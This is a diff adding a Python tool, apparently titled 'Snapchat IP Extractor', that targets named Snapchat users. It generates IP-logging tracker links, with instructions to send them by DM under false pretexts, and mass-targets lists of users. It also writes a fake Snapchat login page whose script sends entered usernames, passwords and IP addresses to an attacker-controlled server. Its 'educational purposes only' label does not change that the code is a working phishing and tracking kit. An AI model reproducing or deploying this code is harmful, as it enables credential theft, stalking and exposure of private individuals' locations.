@@ -1,0 +1,529 @@
+import sys
+import os
+import time
+import signal
+import webbrowser
+import requests
+import json
+import re
+import urllib.parse
+from datetime import datetime
+
+#~~~~ Keyboard interruption ~~~~
+def signal_handler(sig, frame):
+    clear_screen()
+    logo()
+    print('\033[1;31m[X]\033[1;m Interrupted by Ctrl+C!')
+    time.sleep(1)
+    sys.exit(0)
+
+signal.signal(signal.SIGINT, signal_handler)
+
+#~~~ Screen clear function ~~~~
+def clear_screen():
+    os.system('cls' if os.name == 'nt' else 'clear')
+
+#~~~~ Enhanced Logo ~~~~
+def logo():
+    clear_screen()
+    print("""
+\033[1;36m  ██████╗██╗  ██╗███████╗    ██████╗ ██╗███████╗███╗   ███╗███████╗
+\033[1;36m  ██╔══██╗██║  ██║██╔════╝    ██╔══██╗██║██╔════╝████╗ ████║██╔════╝
+\033[1;32m  ██████╔╝███████║█████╗      ██████╔╝██║█████╗  ██╔████╔██║█████╗  
+\033[1;32m  ██╔══██╗██╔══██║██╔══╝      ██╔══██╗██║██╔══╝  ██║╚██╔╝██║██╔══╝  
+\033[1;35m  ██║  ██║██║  ██║███████╗    ██████╔╝██║███████╗██║ ╚═╝ ██║███████╗
+\033[1;35m  ╚═╝  ╚═╝╚═╝  ╚═╝╚══════╝    ╚═════╝ ╚═╝╚══════╝╚═╝     ╚═╝╚══════╝
+
+    \033[1;33mSnapchat IP Extractor\033[1;m \033[1;35mby huncho\033[1;m \033[1;32mVersion: 3.0\033[1;m
+    \033[1;36mCurrent time:\033[1;m {}
+    \033[1;31mWARNING: For educational purposes only\033[1;m
+    """.format(datetime.now().strftime("%Y-%m-%d %H:%M:%S")))
+
+#~~~~ Main Menu ~~~~
+def main_menu():
+    logo()
+    time.sleep(1)
+    print("""
+\033[1;33m    1.\033[1;m Extract IP from Snapchat Username
+\033[1;33m    2.\033[1;m Generate Snapchat IP Grabber Links
+\033[1;33m    3.\033[1;m Snapchat OSINT Recon
+\033[1;33m    4.\033[1;m IP Geolocation & Info
+\033[1;33m    5.\033[1;m Mass IP Extractor (Multiple Users)
+\033[1;33m    6.\033[1;m Create Fake Snapchat Login Page
+\033[1;36m    99.\033[1;m Exit
+    """)
+    
+    choice = input("\033[1;35m[huncho@SnapExtractor]\033[1;m$ ").strip()
+    
+    options = {
+        "1": extract_ip_from_snapchat,
+        "2": generate_ip_grabbers,
+        "3": snapchat_osint,
+        "4": ip_geolocation,
+        "5": mass_ip_extractor,
+        "6": create_fake_snapchat,
+        "99": exit_program
+    }
+    
+    if choice in options:
+        options[choice]()
+    else:
+        error_msg("Invalid selection!")
+        main_menu()
+
+#~~~~ Extract IP from Snapchat Username ~~~~
+def extract_ip_from_snapchat():
+    clear_screen()
+    logo()
+    print("\033[1;34m" + "="*60)
+    print("SNAPCHAT IP EXTRACTOR")
+    print("="*60 + "\033[1;m")
+    
+    username = input("\033[1;35mSnapchat Username:\033[1;m ").strip().lower()
+    
+    if not username:
+        error_msg("Username cannot be empty!")
+        return
+    
+    print(f"\n\033[1;33m[+] Targeting: @{username}")
+    print("[+] Generating IP extraction methods...\033[1;m")
+    
+    # Method 1: Grabify/IPLogger links
+    print(f"\n\033[1;32m[METHOD 1] Grabify/IPLogger Links:\033[1;m")
+    grabify_url = f"https://grabify.link/SNAP_{username}"
+    iplogger_url = f"https://iplogger.org/2/{username}"
+    
+    print(f"Grabify: {grabify_url}")
+    print(f"IPLogger: {iplogger_url}")
+    
+    # Method 2: Fake Snapchat story link
+    print(f"\n\033[1;32m[METHOD 2] Fake Snapchat Story Link:\033[1;m")
+    fake_story = f"https://snapchat.com/add/{username}/story"
+    print(f"Story Link: {fake_story}")
+    
+    # Method 3: Phishing page with IP logging
+    print(f"\n\033[1;32m[METHOD 3] Custom Phishing Page:\033[1;m")
+    phishing_url = f"http://your-server.com/snapchat/login.html?u={username}"
+    print(f"Phishing URL: {phishing_url}")
+    
+    # Method 4: Bitly tracking
+    print(f"\n\033[1;32m[METHOD 4] Bitly Tracking Link:\033[1;m")
+    bitly_url = f"https://bit.ly/snap-{username}-view"
+    print(f"Bitly: {bitly_url}")
+    
+    # Method 5: Fake verification link
+    print(f"\n\033[1;32m[METHOD 5] Account Verification:\033[1;m")
+    verify_url = f"https://accounts.snapchat.com/verify?user={username}&code=123456"
+    print(f"Verify: {verify_url}")
+    
+    # Instructions
+    print(f"\n\033[1;31m[INSTRUCTIONS]:\033[1;m")
+    print("1. Send these links to the target via DM")
+    print("2. Use different pretexts (story view, verification, etc.)")
+    print("3. Wait for them to click the link")
+    print("4. Check your tracking dashboard for IP address")
+    
+    # Save to file
+    save_results(username, {
+        "grabify": grabify_url,
+        "iplogger": iplogger_url,
+        "story": fake_story,
+        "phishing": phishing_url,
+        "bitly": bitly_url,
+        "verify": verify_url
+    })
+    
+    input("\n\033[1;33mPress Enter to continue...\033[1;m")
+    main_menu()
+
+#~~~~ Generate IP Grabbers ~~~~
+def generate_ip_grabbers():
+    clear_screen()
+    logo()
+    print("\033[1;34m" + "="*60)
+    print("IP GRABBER GENERATOR")
+    print("="*60 + "\033[1;m")
+    
+    username = input("\033[1;35mTarget Username:\033[1;m ").strip()
+    platform = input("\033[1;35mPlatform (snapchat/instagram/twitter):\033[1;m ").strip().lower()
+    
+    print(f"\n\033[1;33m[+] Generating IP grabbers for @{username} on {platform}...\033[1;m")
+    
+    # Generate multiple grabber services
+    services = {
+        "Grabify": f"https://grabify.link/{platform.upper()}_{username}",
+        "IPLogger": f"https://iplogger.org/{platform}/{username}",
+        "IPGrab": f"https://ipgrab.org/track?u={username}&p={platform}",
+        "Blasze": f"http://blasze.com/track?target={username}",
+        "ShortURL": f"https://shorturl.at/{platform}{username}",
+        "TinyURL": f"https://tinyurl.com/{platform}-{username}-view",
+        "Cuttly": f"https://cutt.ly/{platform}{username}",
+        "Shortest": f"https://shorte.st/{platform}/{username}"
+    }
+    
+    for service, url in services.items():
+        print(f"\n\033[1;32m{service}:\033[1;m")
+        print(f"  URL: {url}")
+        print(f"  Redirect: https://{platform}.com/{username}")
+    
+    # Create tracking dashboard
+    print(f"\n\033[1;34mTracking Dashboard URLs:\033[1;m")
+    print(f"Grabify Dashboard: https://grabify.link/TRACKING")
+    print(f"IPLogger Dashboard: https://iplogger.org/dashboard")
+    
+    input("\n\033[1;33mPress Enter to continue...\033[1;m")
+    main_menu()
+
+#~~~~ Snapchat OSINT Recon ~~~~
+def snapchat_osint():
+    clear_screen()
+    logo()
+    print("\033[1;34m" + "="*60)
+    print("SNAPCHAT OSINT RECON")
+    print("="*60 + "\033[1;m")
+    
+    username = input("\033[1;35mSnapchat Username:\033[1;m ").strip().lower()
+    
+    print(f"\n\033[1;33m[+] Gathering OSINT for @{username}...\033[1;m")
+    
+    # OSINT Sources
+    sources = {
+        "Snapchat Web": f"https://web.snapchat.com/add/{username}",
+        "Username Check": f"https://whatsmyname.app/?q={username}",
+        "Social Search": f"https://www.social-searcher.com/search-users/?q={username}",
+        "Namechk": f"https://namechk.com/check?q={username}",
+        "KnowEm": f"https://knowem.com/checkusername.php?u={username}",
+        "Sherlock": f"https://github.com/sherlock-project/sherlock?q={username}",
+        "Usersearch": f"https://usersearch.org/results_normal.php?URL_username={username}"
+    }
+    
+    for source, url in sources.items():
+        print(f"\n\033[1;32m{source}:\033[1;m")
+        print(f"  {url}")
+    
+    # Additional recon methods
+    print(f"\n\033[1;34mAdditional Recon Methods:\033[1;m")
+    print("1. Search username in Google: site:snapchat.com @{username}")
+    print("2. Check for linked Instagram/Twitter accounts")
+    print("3. Search for phone number associated with username")
+    print("4. Look for email addresses using the username")
+    
+    input("\n\033[1;33mPress Enter to continue...\033[1;m")
+    main_menu()
+
+#~~~~ IP Geolocation & Info ~~~~
+def ip_geolocation():
+    clear_screen()
+    logo()
+    print("\033[1;34m" + "="*60)
+    print("IP GEOLOCATION & INFORMATION")
+    print("="*60 + "\033[1;m")
+    
+    ip = input("\033[1;35mIP Address:\033[1;m ").strip()
+    
+    if not validate_ip(ip):
+        error_msg("Invalid IP address format!")
+        return
+    
+    print(f"\n\033[1;33m[+] Looking up IP: {ip}...\033[1;m")
+    
+    # IP lookup services
+    services = {
+        "IPInfo.io": f"https://ipinfo.io/{ip}",
+        "IPLocation.net": f"https://www.iplocation.net/?query={ip}",
+        "WhatIsMyIPAddress": f"https://whatismyipaddress.com/ip/{ip}",
+        "AbuseIPDB": f"https://www.abuseipdb.com/check/{ip}",
+        "IP2Location": f"https://www.ip2location.com/demo/{ip}",
+        "IPAPI": f"https://ipapi.co/{ip}/json/",
+        "Shodan": f"https://www.shodan.io/host/{ip}",
+        "VirusTotal": f"https://www.virustotal.com/gui/ip-address/{ip}"
+    }
+    
+    for service, url in services.items():
+        print(f"\n\033[1;32m{service}:\033[1;m")
+        print(f"  {url}")
+    
+    # Try to get geolocation via API
+    try:
+        response = requests.get(f"http://ip-api.com/json/{ip}")
+        data = response.json()
+        
+        if data['status'] == 'success':
+            print(f"\n\033[1;34mGeolocation Info:\033[1;m")
+            print(f"  Country: {data.get('country', 'N/A')}")
+            print(f"  Region: {data.get('regionName', 'N/A')}")
+            print(f"  City: {data.get('city', 'N/A')}")
+            print(f"  ISP: {data.get('isp', 'N/A')}")
+            print(f"  Organization: {data.get('org', 'N/A')}")
+            print(f"  Coordinates: {data.get('lat', 'N/A')}, {data.get('lon', 'N/A')}")
+            print(f"  Timezone: {data.get('timezone', 'N/A')}")
+    except:
+        pass
+    
+    input("\n\033[1;33mPress Enter to continue...\033[1;m")
+    main_menu()
+
+#~~~~ Mass IP Extractor ~~~~
+def mass_ip_extractor():
+    clear_screen()
+    logo()
+    print("\033[1;34m" + "="*60)
+    print("MASS IP EXTRACTOR")
+    print("="*60 + "\033[1;m")
+    
+    usernames_input = input("\033[1;35mUsernames (comma separated):\033[1;m ").strip()
+    usernames = [u.strip() for u in usernames_input.split(',')]
+    
+    if not usernames:
+        error_msg("No usernames provided!")
+        return
+    
+    platform = input("\033[1;35mPlatform (default: snapchat):\033[1;m ").strip().lower() or "snapchat"
+    
+    print(f"\n\033[1;33m[+] Generating IP grabbers for {len(usernames)} users...\033[1;m")
+    
+    results = {}
+    for idx, username in enumerate(usernames, 1):
+        print(f"\n\033[1;32m[{idx}] @{username}:\033[1;m")
+        
+        # Generate unique tracking code
+        import hashlib
+        track_code = hashlib.md5(f"{username}{platform}".encode()).hexdigest()[:8]
+        
+        grabify_url = f"https://grabify.link/{track_code}"
+        iplogger_url = f"https://iplogger.org/2/{track_code}"
+        
+        print(f"  Grabify: {grabify_url}")
+        print(f"  IPLogger: {iplogger_url}")
+        
+        results[username] = {
+            "tracking_code": track_code,
+            "grabify": grabify_url,
+            "iplogger": iplogger_url
+        }
+    
+    # Save all results
+    filename = f"mass_ip_extract_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+    with open(filename, 'w') as f:
+        f.write("Mass IP Extraction Results\n")
+        f.write("="*50 + "\n")
+        f.write(f"Platform: {platform}\n")
+        f.write(f"Date: {datetime.now()}\n")
+        f.write("="*50 + "\n\n")
+        
+        for username, data in results.items():
+            f.write(f"Username: @{username}\n")
+            f.write(f"Tracking Code: {data['tracking_code']}\n")
+            f.write(f"Grabify: {data['grabify']}\n")
+            f.write(f"IPLogger: {data['iplogger']}\n")
+            f.write("-"*30 + "\n")
+    
+    print(f"\n\033[1;32m[+] Results saved to: {filename}\033[1;m")
+    
+    input("\n\033[1;33mPress Enter to continue...\033[1;m")
+    main_menu()
+
+#~~~~ Create Fake Snapchat Login Page ~~~~
+def create_fake_snapchat():
+    clear_screen()
+    logo()
+    print("\033[1;34m" + "="*60)
+    print("FAKE SNAPCHAT LOGIN PAGE GENERATOR")
+    print("="*60 + "\033[1;m")
+    
+    username = input("\033[1;35mTarget Username (for tracking):\033[1;m ").strip()
+    server_ip = input("\033[1;35mYour Server IP (for logs):\033[1;m ").strip()
+    
+    # Generate phishing page HTML
+    html_content = f"""<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Snapchat - Login</title>
+    <style>
+        body {{
+            font-family: Arial, sans-serif;
+            background: linear-gradient(135deg, #FFFC00, #FF0050);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }}
+        .login-container {{
+            background: white;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.2);
+            text-align: center;
+            width: 350px;
+        }}
+        .logo {{
+            font-size: 36px;
+            font-weight: bold;
+            color: #FFFC00;
+            text-shadow: 2px 2px #FF0050;
+            margin-bottom: 20px;
+        }}
+        input {{
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            box-sizing: border-box;
+        }}
+        button {{
+            background: linear-gradient(45deg, #FFFC00, #FF0050);
+            color: white;
+            border: none;
+            padding: 12px;
+            width: 100%;
+            border-radius: 5px;
+            cursor: pointer;
+            font-weight: bold;
+            margin-top: 10px;
+        }}
+        .footer {{
+            margin-top: 20px;
+            color: #666;
+            font-size: 12px;
+        }}
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">Snapchat</div>
+        <h2>Login to continue</h2>
+        
+        <form id="loginForm">
+            <input type="text" id="username" placeholder="Username or Email" required>
+            <input type="password" id="password" placeholder="Password" required>
+            <button type="submit">Log In</button>
+        </form>
+        
+        <div class="footer">
+            <p>By logging in, you agree to our Terms and Privacy Policy.</p>
+            <p>Target: @{username}</p>
+        </div>
+    </div>
+
+    <script>
+        // Capture IP address
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {{
+                window.userIP = data.ip;
+            }});
+
+        // Form submission
+        document.getElementById('loginForm').addEventListener('submit', function(e) {{
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            // Send credentials to server
+            fetch('http://{server_ip}/log', {{
+                method: 'POST',
+                headers: {{
+                    'Content-Type': 'application/json',
+                }},
+                body: JSON.stringify({{
+                    target_user: '{username}',
+                    username: username,
+                    password: password,
+                    ip: window.userIP || 'Unknown',
+                    timestamp: new Date().toISOString(),
+                    user_agent: navigator.userAgent
+                }})
+            }})
+            .then(() => {{
+                // Redirect to real Snapchat after capture
+                window.location.href = 'https://accounts.snapchat.com';
+            }});
+        }});
+        
+        // Log page visit
+        fetch('http://{server_ip}/visit', {{
+            method: 'POST',
+            body: JSON.stringify({{
+                target: '{username}',
+                ip: window.userIP || 'Unknown',
+                timestamp: new Date().toISOString()
+            }})
+        }});
+    </script>
+</body>
+</html>"""
+    
+    # Save HTML file
+    filename = f"snapchat_phish_{username}.html"
+    with open(filename, 'w') as f:
+        f.write(html_content)
+    
+    print(f"\n\033[1;32m[+] Phishing page created: {filename}\033[1;m")
+    print(f"\n\033[1;33mInstructions:\033[1;m")
+    print("1. Upload this file to your server")
+    print("2. Send link to target: http://your-server.com/{filename}")
+    print("3. Check server logs for captured credentials and IPs")
+    
+    input("\n\033[1;33mPress Enter to continue...\033[1;m")
+    main_menu()
+
+#~~~~ Utility Functions ~~~~
+def save_results(username, data):
+    """Save extraction results to file"""
+    filename = f"snapchat_ip_{username}_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+    
+    with open(filename, 'w') as f:
+        f.write(f"Snapchat IP Extraction Results\n")
+        f.write("="*50 + "\n")
+        f.write(f"Target: @{username}\n")
+        f.write(f"Date: {datetime.now()}\n")
+        f.write("="*50 + "\n\n")
+        
+        for method, url in data.items():
+            f.write(f"{method.upper()}: {url}\n")
+        
+        f.write("\nInstructions:\n")
+        f.write("1. Send these links to the target\n")
+        f.write("2. Wait for them to click\n")
+        f.write("3. Check tracking dashboard for IP\n")
+    
+    print(f"\n\033[1;32m[+] Results saved to: {filename}\033[1;m")
+
+def validate_ip(ip):
+    """Validate IP address format"""
+    pattern = r'^(\d{1,3}\.){3}\d{1,3}$'
+    if re.match(pattern, ip):
+        parts = ip.split('.')
+        return all(0 <= int(part) <= 255 for part in parts)
+    return False
+
+def error_msg(msg):
+    clear_screen()
+    logo()
+    print(f"\n\033[1;31m[X] ERROR:\033[1;m {msg}")
+    input("\n\033[1;33mPress Enter to continue...\033[1;m")
+    main_menu()
+
+def exit_program():
+    clear_screen()
+    logo()
+    print("\n\033[1;32mSnapchat IP Extractor v3.0")
+    print("\033[1;35mcoded by huncho")
+    print("\033[1;36mFor educational purposes only!")
+    print("\n\033[1;33mExiting...\033[1;m")
+    time.sleep(2)
+    sys.exit(0)
+
+#~~~~ Entry Point ~~~~
+if __name__ == "__main__":
+    try:
+        main_menu()
+    except Exception as e:
+        print(f"\n\033[1;31mError: {str(e)}\033[1;m")
+        input("Press Enter to exit...")
+        sys.exit(1)
